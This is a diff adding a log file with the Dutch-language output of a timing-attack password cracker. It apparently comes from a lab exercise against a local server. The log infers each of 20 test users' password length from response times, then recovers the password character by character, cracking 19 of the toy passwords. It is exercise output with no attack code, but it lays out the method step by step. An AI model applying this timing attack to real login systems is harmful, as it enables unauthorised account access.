@@ -1,0 +1,600 @@
+Unknown username. Access Denied.
+================================================================================
+TIMING ATTACK: Automatisch Wachtwoorden Kraken
+================================================================================
+NOTE: Make sure the server is running!
+================================================================================
+
+Starting password cracking attack...
+This will take a few minutes...
+
+Testing server connectivity...
+✓ Server is reachable
+
+================================================================================
+Cracking password for: user1
+================================================================================
+
+Stap 1: Bepaal wachtwoordlengte...
+  Top 5 lengtes met langste response tijden:
+    1. Lengte 4: 13.77ms ← WAARSCHIJNLIJKE LENGTE
+    2. Lengte 23: 4.14ms
+    3. Lengte 16: 3.80ms
+    4. Lengte 22: 3.72ms
+    5. Lengte 8: 3.63ms
+  → Geschatte lengte: 4 karakters
+
+Stap 2: Kraak karakter voor karakter...
+  Pos 1/4: 'a' (24.4ms) → 'a'
+  Pos 2/4: 'b' (33.9ms) → 'ab'
+  Pos 3/4: 'c' (44.2ms) → 'abc'
+  Pos 4/4: 'd' → 'abcd' ✓ GEVONDEN!
+
+================================================================================
+Cracking password for: user2
+================================================================================
+
+Stap 1: Bepaal wachtwoordlengte...
+  Top 5 lengtes met langste response tijden:
+    1. Lengte 5: 13.61ms ← WAARSCHIJNLIJKE LENGTE
+    2. Lengte 13: 3.93ms
+    3. Lengte 12: 3.90ms
+    4. Lengte 20: 3.63ms
+    5. Lengte 17: 3.60ms
+  → Geschatte lengte: 5 karakters
+
+Stap 2: Kraak karakter voor karakter...
+  Pos 1/5: 't' (24.1ms) → 't'
+  Pos 2/5: 'e' (34.2ms) → 'te'
+  Pos 3/5: 's' (44.1ms) → 'tes'
+  Pos 4/5: 't' (54.6ms) → 'test'
+  Pos 5/5: '5' → 'test5' ✓ GEVONDEN!
+
+================================================================================
+Cracking password for: user3
+================================================================================
+
+Stap 1: Bepaal wachtwoordlengte...
+  Top 5 lengtes met langste response tijden:
+    1. Lengte 6: 13.77ms ← WAARSCHIJNLIJKE LENGTE
+    2. Lengte 5: 3.76ms
+    3. Lengte 23: 3.58ms
+    4. Lengte 12: 3.51ms
+    5. Lengte 20: 3.34ms
+  → Geschatte lengte: 6 karakters
+
+Stap 2: Kraak karakter voor karakter...
+  Pos 1/6: 'p' (23.8ms) → 'p'
+  Pos 2/6: 'a' (33.7ms) → 'pa'
+  Pos 3/6: 's' (43.9ms) → 'pas'
+  Pos 4/6: 's' (54.0ms) → 'pass'
+  Pos 5/6: '6' (64.6ms) → 'pass6'
+  Pos 6/6: '7' → 'pass67' ✓ GEVONDEN!
+
+================================================================================
+Cracking password for: user4
+================================================================================
+
+Stap 1: Bepaal wachtwoordlengte...
+  Top 5 lengtes met langste response tijden:
+    1. Lengte 7: 13.72ms ← WAARSCHIJNLIJKE LENGTE
+    2. Lengte 8: 3.71ms
+    3. Lengte 18: 3.47ms
+    4. Lengte 21: 3.47ms
+    5. Lengte 6: 3.29ms
+  → Geschatte lengte: 7 karakters
+
+Stap 2: Kraak karakter voor karakter...
+  Pos 1/7: 's' (23.7ms) → 's'
+  Pos 2/7: 'e' (33.8ms) → 'se'
+  Pos 3/7: 'c' (44.1ms) → 'sec'
+  Pos 4/7: 'u' (54.8ms) → 'secu'
+  Pos 5/7: 'r' (64.1ms) → 'secur'
+  Pos 6/7: 'e' (75.1ms) → 'secure'
+  Pos 7/7: '7' → 'secure7' ✓ GEVONDEN!
+
+================================================================================
+Cracking password for: user5
+================================================================================
+
+Stap 1: Bepaal wachtwoordlengte...
+  Top 5 lengtes met langste response tijden:
+    1. Lengte 8: 13.40ms ← WAARSCHIJNLIJKE LENGTE
+    2. Lengte 13: 3.80ms
+    3. Lengte 4: 3.62ms
+    4. Lengte 6: 3.55ms
+    5. Lengte 10: 3.54ms
+  → Geschatte lengte: 8 karakters
+
+Stap 2: Kraak karakter voor karakter...
+  Pos 1/8: 'p' (24.3ms) → 'p'
+  Pos 2/8: 'a' (33.9ms) → 'pa'
+  Pos 3/8: 's' (43.8ms) → 'pas'
+  Pos 4/8: 's' (53.9ms) → 'pass'
+  Pos 5/8: 'w' (64.4ms) → 'passw'
+  Pos 6/8: 'o' (75.0ms) → 'passwo'
+  Pos 7/8: 'r' (84.5ms) → 'passwor'
+  Pos 8/8: 'd' → 'password' ✓ GEVONDEN!
+
+================================================================================
+Cracking password for: user6
+================================================================================
+
+Stap 1: Bepaal wachtwoordlengte...
+  Top 5 lengtes met langste response tijden:
+    1. Lengte 9: 13.46ms ← WAARSCHIJNLIJKE LENGTE
+    2. Lengte 4: 3.77ms
+    3. Lengte 14: 3.60ms
+    4. Lengte 7: 3.57ms
+    5. Lengte 12: 3.56ms
+  → Geschatte lengte: 9 karakters
+
+Stap 2: Kraak karakter voor karakter...
+  Pos 1/9: 'm' (23.5ms) → 'm'
+  Pos 2/9: 'y' (33.6ms) → 'my'
+  Pos 3/9: 's' (43.9ms) → 'mys'
+  Pos 4/9: 'e' (55.5ms) → 'myse'
+  Pos 5/9: 'c' (65.6ms) → 'mysec'
+  Pos 6/9: 'r' (74.5ms) → 'mysecr'
+  Pos 7/9: 'e' (84.9ms) → 'mysecre'
+  Pos 8/9: 't' (94.3ms) → 'mysecret'
+  Pos 9/9: '9' → 'mysecret9' ✓ GEVONDEN!
+
+================================================================================
+Cracking password for: user7
+================================================================================
+
+Stap 1: Bepaal wachtwoordlengte...
+  Top 5 lengtes met langste response tijden:
+    1. Lengte 10: 14.01ms ← WAARSCHIJNLIJKE LENGTE
+    2. Lengte 13: 3.78ms
+    3. Lengte 4: 3.73ms
+    4. Lengte 6: 3.69ms
+    5. Lengte 5: 3.68ms
+  → Geschatte lengte: 10 karakters
+
+Stap 2: Kraak karakter voor karakter...
+  Pos 1/10: 't' (24.1ms) → 't'
+  Pos 2/10: 'e' (34.4ms) → 'te'
+  Pos 3/10: 's' (44.1ms) → 'tes'
+  Pos 4/10: 't' (54.1ms) → 'test'
+  Pos 5/10: 'i' (64.6ms) → 'testi'
+  Pos 6/10: 'n' (75.3ms) → 'testin'
+  Pos 7/10: 'g' (84.8ms) → 'testing'
+  Pos 8/10: '1' (94.6ms) → 'testing1'
+  Pos 9/10: '2' (104.9ms) → 'testing12'
+  Pos 10/10: '3' → 'testing123' ✓ GEVONDEN!
+
+================================================================================
+Cracking password for: user8
+================================================================================
+
+Stap 1: Bepaal wachtwoordlengte...
+  Top 5 lengtes met langste response tijden:
+    1. Lengte 10: 13.63ms ← WAARSCHIJNLIJKE LENGTE
+    2. Lengte 6: 4.45ms
+    3. Lengte 4: 4.40ms
+    4. Lengte 15: 4.37ms
+    5. Lengte 5: 4.33ms
+  → Geschatte lengte: 10 karakters
+
+Stap 2: Kraak karakter voor karakter...
+  Pos 1/10: 'v' (23.5ms) → 'v'
+  Pos 2/10: 'e' (34.4ms) → 've'
+  Pos 3/10: 'r' (44.0ms) → 'ver'
+  Pos 4/10: 'y' (53.9ms) → 'very'
+  Pos 5/10: 's' (64.4ms) → 'verys'
+  Pos 6/10: 'e' (74.4ms) → 'veryse'
+  Pos 7/10: 'c' (85.4ms) → 'verysec'
+  Pos 8/10: 'u' (95.0ms) → 'verysecu'
+  Pos 9/10: 'r' (104.9ms) → 'verysecur'
+  Pos 10/10: 'e' → 'verysecure' ✓ GEVONDEN!
+
+================================================================================
+Cracking password for: user9
+================================================================================
+
+Stap 1: Bepaal wachtwoordlengte...
+  Top 5 lengtes met langste response tijden:
+    1. Lengte 10: 13.29ms ← WAARSCHIJNLIJKE LENGTE
+    2. Lengte 13: 3.49ms
+    3. Lengte 4: 3.47ms
+    4. Lengte 18: 3.44ms
+    5. Lengte 8: 3.43ms
+  → Geschatte lengte: 10 karakters
+
+Stap 2: Kraak karakter voor karakter...
+  Pos 1/10: 'h' (23.7ms) → 'h'
+  Pos 2/10: 'e' (33.9ms) → 'he'
+  Pos 3/10: 'l' (43.6ms) → 'hel'
+  Pos 4/10: 'l' (54.1ms) → 'hell'
+  Pos 5/10: 'o' (64.2ms) → 'hello'
+  Pos 6/10: '1' (75.4ms) → 'hello1'
+  Pos 7/10: '2' (84.7ms) → 'hello12'
+  Pos 8/10: '3' (95.6ms) → 'hello123'
+  Pos 9/10: '4' (104.7ms) → 'hello1234'
+  Pos 10/10: '5' → 'hello12345' ✓ GEVONDEN!
+
+================================================================================
+Cracking password for: user10
+================================================================================
+
+Stap 1: Bepaal wachtwoordlengte...
+  Top 5 lengtes met langste response tijden:
+    1. Lengte 12: 13.50ms ← WAARSCHIJNLIJKE LENGTE
+    2. Lengte 8: 5.96ms
+    3. Lengte 7: 3.80ms
+    4. Lengte 4: 3.51ms
+    5. Lengte 5: 3.50ms
+  → Geschatte lengte: 12 karakters
+
+Stap 2: Kraak karakter voor karakter...
+  Pos 1/12: 'p' (24.0ms) → 'p'
+  Pos 2/12: 'a' (35.0ms) → 'pa'
+  Pos 3/12: 's' (44.0ms) → 'pas'
+  Pos 4/12: 's' (54.2ms) → 'pass'
+  Pos 5/12: 'w' (64.8ms) → 'passw'
+  Pos 6/12: 'o' (74.3ms) → 'passwo'
+  Pos 7/12: 'r' (85.4ms) → 'passwor'
+  Pos 8/12: 'd' (94.8ms) → 'password'
+  Pos 9/12: '1' (104.6ms) → 'password1'
+  Pos 10/12: '2' (115.2ms) → 'password12'
+  Pos 11/12: '3' (125.2ms) → 'password123'
+  Pos 12/12: '4' → 'password1234' ✓ GEVONDEN!
+
+================================================================================
+Cracking password for: user11
+================================================================================
+
+Stap 1: Bepaal wachtwoordlengte...
+  Top 5 lengtes met langste response tijden:
+    1. Lengte 12: 14.86ms ← WAARSCHIJNLIJKE LENGTE
+    2. Lengte 22: 6.56ms
+    3. Lengte 14: 6.20ms
+    4. Lengte 9: 5.57ms
+    5. Lengte 6: 4.70ms
+  → Geschatte lengte: 12 karakters
+
+Stap 2: Kraak karakter voor karakter...
+  Pos 1/12: 's' (23.6ms) → 's'
+  Pos 2/12: 'e' (33.6ms) → 'se'
+  Pos 3/12: 'c' (43.9ms) → 'sec'
+  Pos 4/12: 'u' (54.6ms) → 'secu'
+  Pos 5/12: 'r' (64.3ms) → 'secur'
+  Pos 6/12: 'e' (74.8ms) → 'secure'
+  Pos 7/12: '1' (84.1ms) → 'secure1'
+  Pos 8/12: '2' (94.3ms) → 'secure12'
+  Pos 9/12: '3' (105.3ms) → 'secure123'
+  Pos 10/12: '4' (115.1ms) → 'secure1234'
+  Pos 11/12: '5' (125.0ms) → 'secure12345'
+  Pos 12/12: '6' → 'secure123456' ✓ GEVONDEN!
+
+================================================================================
+Cracking password for: user12
+================================================================================
+
+Stap 1: Bepaal wachtwoordlengte...
+  Top 5 lengtes met langste response tijden:
+    1. Lengte 13: 13.24ms ← WAARSCHIJNLIJKE LENGTE
+    2. Lengte 4: 3.45ms
+    3. Lengte 6: 3.45ms
+    4. Lengte 7: 3.40ms
+    5. Lengte 11: 3.37ms
+  → Geschatte lengte: 13 karakters
+
+Stap 2: Kraak karakter voor karakter...
+  Pos 1/13: 't' (23.6ms) → 't'
+  Pos 2/13: 'e' (33.8ms) → 'te'
+  Pos 3/13: 's' (43.9ms) → 'tes'
+  Pos 4/13: 't' (54.7ms) → 'test'
+  Pos 5/13: 'i' (64.1ms) → 'testi'
+  Pos 6/13: 'n' (74.5ms) → 'testin'
+  Pos 7/13: 'g' (84.3ms) → 'testing'
+  Pos 8/13: '9' (94.7ms) → 'testing9'
+  Pos 9/13: '8' (105.2ms) → 'testing98'
+  Pos 10/13: '7' (114.6ms) → 'testing987'
+  Pos 11/13: '6' (125.3ms) → 'testing9876'
+  Pos 12/13: '5' (135.7ms) → 'testing98765'
+  Pos 13/13: '4' → 'testing987654' ✓ GEVONDEN!
+
+================================================================================
+Cracking password for: user13
+================================================================================
+
+Stap 1: Bepaal wachtwoordlengte...
+  Top 5 lengtes met langste response tijden:
+    1. Lengte 14: 13.26ms ← WAARSCHIJNLIJKE LENGTE
+    2. Lengte 15: 3.37ms
+    3. Lengte 8: 3.13ms
+    4. Lengte 7: 3.09ms
+    5. Lengte 21: 3.04ms
+  → Geschatte lengte: 14 karakters
+
+Stap 2: Kraak karakter voor karakter...
+  Pos 1/14: 's' (23.5ms) → 's'
+  Pos 2/14: 'u' (33.4ms) → 'su'
+  Pos 3/14: 'p' (44.0ms) → 'sup'
+  Pos 4/14: 'e' (54.1ms) → 'supe'
+  Pos 5/14: 'r' (64.1ms) → 'super'
+  Pos 6/14: 's' (74.4ms) → 'supers'
+  Pos 7/14: 'e' (84.2ms) → 'superse'
+  Pos 8/14: 'c' (94.9ms) → 'supersec'
+  Pos 9/14: 'r' (104.2ms) → 'supersecr'
+  Pos 10/14: 'e' (114.6ms) → 'supersecre'
+  Pos 11/14: 't' (125.0ms) → 'supersecret'
+  Pos 12/14: '1' (135.7ms) → 'supersecret1'
+  Pos 13/14: '2' (145.2ms) → 'supersecret12'
+  Pos 14/14: '3' → 'supersecret123' ✓ GEVONDEN!
+
+================================================================================
+Cracking password for: user14
+================================================================================
+
+Stap 1: Bepaal wachtwoordlengte...
+  Top 5 lengtes met langste response tijden:
+    1. Lengte 15: 12.85ms ← WAARSCHIJNLIJKE LENGTE
+    2. Lengte 4: 3.29ms
+    3. Lengte 20: 3.01ms
+    4. Lengte 22: 2.95ms
+    5. Lengte 23: 2.92ms
+  → Geschatte lengte: 15 karakters
+
+Stap 2: Kraak karakter voor karakter...
+  Pos 1/15: 'm' (23.0ms) → 'm'
+  Pos 2/15: 'y' (33.8ms) → 'my'
+  Pos 3/15: 'p' (43.7ms) → 'myp'
+  Pos 4/15: 'a' (54.3ms) → 'mypa'
+  Pos 5/15: 's' (64.8ms) → 'mypas'
+  Pos 6/15: 's' (74.4ms) → 'mypass'
+  Pos 7/15: 'w' (84.7ms) → 'mypassw'
+  Pos 8/15: 'o' (94.7ms) → 'mypasswo'
+  Pos 9/15: 'r' (105.7ms) → 'mypasswor'
+  Pos 10/15: 'd' (114.9ms) → 'mypassword'
+  Pos 11/15: '1' (125.0ms) → 'mypassword1'
+  Pos 12/15: '2' (134.8ms) → 'mypassword12'
+  Pos 13/15: '3' (145.8ms) → 'mypassword123'
+  Pos 14/15: '4' (156.6ms) → 'mypassword1234'
+  Pos 15/15: '5' → 'mypassword12345' ✓ GEVONDEN!
+
+================================================================================
+Cracking password for: user15
+================================================================================
+
+Stap 1: Bepaal wachtwoordlengte...
+  Top 5 lengtes met langste response tijden:
+    1. Lengte 16: 13.49ms ← WAARSCHIJNLIJKE LENGTE
+    2. Lengte 12: 3.46ms
+    3. Lengte 13: 3.42ms
+    4. Lengte 15: 3.29ms
+    5. Lengte 17: 3.26ms
+  → Geschatte lengte: 16 karakters
+
+Stap 2: Kraak karakter voor karakter...
+  Pos 1/16: 'v' (23.7ms) → 'v'
+  Pos 2/16: 'e' (33.7ms) → 've'
+  Pos 3/16: 'r' (43.9ms) → 'ver'
+  Pos 4/16: 'y' (54.0ms) → 'very'
+  Pos 5/16: 'l' (64.2ms) → 'veryl'
+  Pos 6/16: 'o' (73.8ms) → 'verylo'
+  Pos 7/16: 'n' (84.6ms) → 'verylon'
+  Pos 8/16: 'g' (95.1ms) → 'verylong'
+  Pos 9/16: 'p' (104.9ms) → 'verylongp'
+  Pos 10/16: 'a' (115.6ms) → 'verylongpa'
+  Pos 11/16: 's' (124.9ms) → 'verylongpas'
+  Pos 12/16: 's' (135.4ms) → 'verylongpass'
+  Pos 13/16: '9' (145.2ms) → 'verylongpass9'
+  Pos 14/16: '8' (155.3ms) → 'verylongpass98'
+  Pos 15/16: '7' (166.1ms) → 'verylongpass987'
+  Pos 16/16: '6' → 'verylongpass9876' ✓ GEVONDEN!
+
+================================================================================
+Cracking password for: user16
+================================================================================
+
+Stap 1: Bepaal wachtwoordlengte...
+  Top 5 lengtes met langste response tijden:
+    1. Lengte 17: 13.29ms ← WAARSCHIJNLIJKE LENGTE
+    2. Lengte 11: 3.01ms
+    3. Lengte 4: 3.00ms
+    4. Lengte 18: 2.95ms
+    5. Lengte 20: 2.85ms
+  → Geschatte lengte: 17 karakters
+
+Stap 2: Kraak karakter voor karakter...
+  Pos 1/17: 'e' (33.6ms) → 'e'
+  Pos 2/17: 'x' (34.1ms) → 'ex'
+  Pos 3/17: 't' (43.7ms) → 'ext'
+  Pos 4/17: 'r' (53.9ms) → 'extr'
+  Pos 5/17: 'e' (64.1ms) → 'extre'
+  Pos 6/17: 'm' (74.2ms) → 'extrem'
+  Pos 7/17: 'e' (84.8ms) → 'extreme'
+  Pos 8/17: 'l' (94.7ms) → 'extremel'
+  Pos 9/17: 'y' (104.9ms) → 'extremely'
+  Pos 10/17: 's' (115.0ms) → 'extremelys'
+  Pos 11/17: 'e' (125.0ms) → 'extremelyse'
+  Pos 12/17: 'c' (135.8ms) → 'extremelysec'
+  Pos 13/17: 'u' (145.9ms) → 'extremelysecu'
+  Pos 14/17: 'r' (155.9ms) → 'extremelysecur'
+  Pos 15/17: 'e' (166.0ms) → 'extremelysecure'
+  Pos 16/17: '1' (175.8ms) → 'extremelysecure1'
+  Pos 17/17: '2' → 'extremelysecure12' ✓ GEVONDEN!
+
+================================================================================
+Cracking password for: user17
+================================================================================
+
+Stap 1: Bepaal wachtwoordlengte...
+  Top 5 lengtes met langste response tijden:
+    1. Lengte 18: 13.37ms ← WAARSCHIJNLIJKE LENGTE
+    2. Lengte 19: 3.47ms
+    3. Lengte 5: 3.34ms
+    4. Lengte 22: 3.27ms
+    5. Lengte 12: 3.22ms
+  → Geschatte lengte: 18 karakters
+
+Stap 2: Kraak karakter voor karakter...
+  Pos 1/18: 't' (23.6ms) → 't'
+  Pos 2/18: 'e' (34.3ms) → 'te'
+  Pos 3/18: 's' (44.7ms) → 'tes'
+  Pos 4/18: 't' (53.8ms) → 'test'
+  Pos 5/18: 'i' (63.9ms) → 'testi'
+  Pos 6/18: 'n' (74.5ms) → 'testin'
+  Pos 7/18: 'g' (84.8ms) → 'testing'
+  Pos 8/18: 'p' (95.1ms) → 'testingp'
+  Pos 9/18: 'a' (105.0ms) → 'testingpa'
+  Pos 10/18: 's' (114.8ms) → 'testingpas'
+  Pos 11/18: 's' (125.0ms) → 'testingpass'
+  Pos 12/18: 'w' (135.5ms) → 'testingpassw'
+  Pos 13/18: 'o' (146.4ms) → 'testingpasswo'
+  Pos 14/18: 'r' (156.3ms) → 'testingpasswor'
+  Pos 15/18: 'd' (166.2ms) → 'testingpassword'
+  Pos 16/18: 'i' (167.0ms) → 'testingpasswordi'
+  Pos 17/18: 'a' (167.4ms) → 'testingpasswordia'
+  Pos 18/18: 'u' (166.8ms) → 'testingpasswordiau'
+
+  → Verificatie van 'testingpasswordiau'...
+  ✗ Niet correct, probeer variaties voor laatste karakter...
+  → Beste gok: 'testingpasswordiax'
+
+================================================================================
+Cracking password for: user18
+================================================================================
+
+Stap 1: Bepaal wachtwoordlengte...
+  Top 5 lengtes met langste response tijden:
+    1. Lengte 19: 13.49ms ← WAARSCHIJNLIJKE LENGTE
+    2. Lengte 21: 3.36ms
+    3. Lengte 7: 3.28ms
+    4. Lengte 24: 3.25ms
+    5. Lengte 5: 3.25ms
+  → Geschatte lengte: 19 karakters
+
+Stap 2: Kraak karakter voor karakter...
+  Pos 1/19: 's' (23.7ms) → 's'
+  Pos 2/19: 'u' (33.7ms) → 'su'
+  Pos 3/19: 'p' (44.3ms) → 'sup'
+  Pos 4/19: 'e' (53.9ms) → 'supe'
+  Pos 5/19: 'r' (64.2ms) → 'super'
+  Pos 6/19: 'l' (74.7ms) → 'superl'
+  Pos 7/19: 'o' (84.1ms) → 'superlo'
+  Pos 8/19: 'n' (94.2ms) → 'superlon'
+  Pos 9/19: 'g' (104.6ms) → 'superlong'
+  Pos 10/19: 'p' (115.0ms) → 'superlongp'
+  Pos 11/19: 'a' (125.5ms) → 'superlongpa'
+  Pos 12/19: 's' (135.3ms) → 'superlongpas'
+  Pos 13/19: 's' (146.0ms) → 'superlongpass'
+  Pos 14/19: 'w' (156.0ms) → 'superlongpassw'
+  Pos 15/19: 'o' (165.9ms) → 'superlongpasswo'
+  Pos 16/19: 'r' (176.5ms) → 'superlongpasswor'
+  Pos 17/19: 'd' (186.7ms) → 'superlongpassword'
+  Pos 18/19: '9' (196.6ms) → 'superlongpassword9'
+  Pos 19/19: '9' → 'superlongpassword99' ✓ GEVONDEN!
+
+================================================================================
+Cracking password for: user19
+================================================================================
+
+Stap 1: Bepaal wachtwoordlengte...
+  Top 5 lengtes met langste response tijden:
+    1. Lengte 20: 13.44ms ← WAARSCHIJNLIJKE LENGTE
+    2. Lengte 21: 3.51ms
+    3. Lengte 16: 3.50ms
+    4. Lengte 11: 3.36ms
+    5. Lengte 5: 3.33ms
+  → Geschatte lengte: 20 karakters
+
+Stap 2: Kraak karakter voor karakter...
+  Pos 1/20: 'v' (23.8ms) → 'v'
+  Pos 2/20: 'e' (33.7ms) → 've'
+  Pos 3/20: 'r' (44.1ms) → 'ver'
+  Pos 4/20: 'y' (53.9ms) → 'very'
+  Pos 5/20: 'v' (64.2ms) → 'veryv'
+  Pos 6/20: 'e' (75.1ms) → 'veryve'
+  Pos 7/20: 'r' (85.1ms) → 'veryver'
+  Pos 8/20: 'y' (94.4ms) → 'veryvery'
+  Pos 9/20: 's' (104.8ms) → 'veryverys'
+  Pos 10/20: 'e' (115.0ms) → 'veryveryse'
+  Pos 11/20: 'c' (125.0ms) → 'veryverysec'
+  Pos 12/20: 'u' (135.7ms) → 'veryverysecu'
+  Pos 13/20: 'r' (145.5ms) → 'veryverysecur'
+  Pos 14/20: 'e' (155.9ms) → 'veryverysecure'
+  Pos 15/20: 'p' (165.9ms) → 'veryverysecurep'
+  Pos 16/20: 'a' (175.9ms) → 'veryverysecurepa'
+  Pos 17/20: 's' (186.5ms) → 'veryverysecurepas'
+  Pos 18/20: 's' (196.2ms) → 'veryverysecurepass'
+  Pos 19/20: '1' (206.4ms) → 'veryverysecurepass1'
+  Pos 20/20: '2' → 'veryverysecurepass12' ✓ GEVONDEN!
+
+================================================================================
+Cracking password for: user20
+================================================================================
+
+Stap 1: Bepaal wachtwoordlengte...
+  Top 5 lengtes met langste response tijden:
+    1. Lengte 22: 13.63ms ← WAARSCHIJNLIJKE LENGTE
+    2. Lengte 11: 3.35ms
+    3. Lengte 4: 3.32ms
+    4. Lengte 6: 3.25ms
+    5. Lengte 23: 3.18ms
+  → Geschatte lengte: 22 karakters
+
+Stap 2: Kraak karakter voor karakter...
+  Pos 1/22: 't' (23.5ms) → 't'
+  Pos 2/22: 'h' (33.8ms) → 'th'
+  Pos 3/22: 'i' (43.9ms) → 'thi'
+  Pos 4/22: 's' (54.1ms) → 'this'
+  Pos 5/22: 'i' (64.5ms) → 'thisi'
+  Pos 6/22: 's' (74.3ms) → 'thisis'
+  Pos 7/22: 'a' (84.8ms) → 'thisisa'
+  Pos 8/22: 'v' (94.5ms) → 'thisisav'
+  Pos 9/22: 'e' (104.7ms) → 'thisisave'
+  Pos 10/22: 'r' (115.2ms) → 'thisisaver'
+  Pos 11/22: 'y' (125.3ms) → 'thisisavery'
+  Pos 12/22: 'l' (136.0ms) → 'thisisaveryl'
+  Pos 13/22: 'o' (145.6ms) → 'thisisaverylo'
+  Pos 14/22: 'n' (155.8ms) → 'thisisaverylon'
+  Pos 15/22: 'g' (165.9ms) → 'thisisaverylong'
+  Pos 16/22: 'p' (176.8ms) → 'thisisaverylongp'
+  Pos 17/22: 'a' (185.8ms) → 'thisisaverylongpa'
+  Pos 18/22: 's' (196.6ms) → 'thisisaverylongpas'
+  Pos 19/22: 's' (207.1ms) → 'thisisaverylongpass'
+  Pos 20/22: '4' (216.8ms) → 'thisisaverylongpass4'
+  Pos 21/22: '5' (226.5ms) → 'thisisaverylongpass45'
+  Pos 22/22: '6' → 'thisisaverylongpass456' ✓ GEVONDEN!
+
+================================================================================
+RESULTATEN: Gekraakte Wachtwoorden
+================================================================================
+
+Username        Gekraakt Wachtwoord            Status    
+--------------------------------------------------------------------------------
+user1           abcd                           ✓ CORRECT 
+user2           test5                          ✓ CORRECT 
+user3           pass67                         ✓ CORRECT 
+user4           secure7                        ✓ CORRECT 
+user5           password                       ✓ CORRECT 
+user6           mysecret9                      ✓ CORRECT 
+user7           testing123                     ✓ CORRECT 
+user8           verysecure                     ✓ CORRECT 
+user9           hello12345                     ✓ CORRECT 
+user10          password1234                   ✓ CORRECT 
+user11          secure123456                   ✓ CORRECT 
+user12          testing987654                  ✓ CORRECT 
+user13          supersecret123                 ✓ CORRECT 
+user14          mypassword12345                ✓ CORRECT 
+user15          verylongpass9876               ✓ CORRECT 
+user16          extremelysecure12              ✓ CORRECT 
+user17          testingpasswordiax             ✗ FAILED  
+user18          superlongpassword99            ✓ CORRECT 
+user19          veryverysecurepass12           ✓ CORRECT 
+user20          thisisaverylongpass456         ✓ CORRECT 
+--------------------------------------------------------------------------------
+
+Totaal tijd: 721.4 seconden (12.0 minuten)
+Succesvol gekraakt: 19/20 wachtwoorden
+Success rate: 95.0%
+
+✓ 19 wachtwoorden gekraakt via timing attack
+⚠ 1 wachtwoorden niet gekraakt (mogelijk noise)
+
+================================================================================
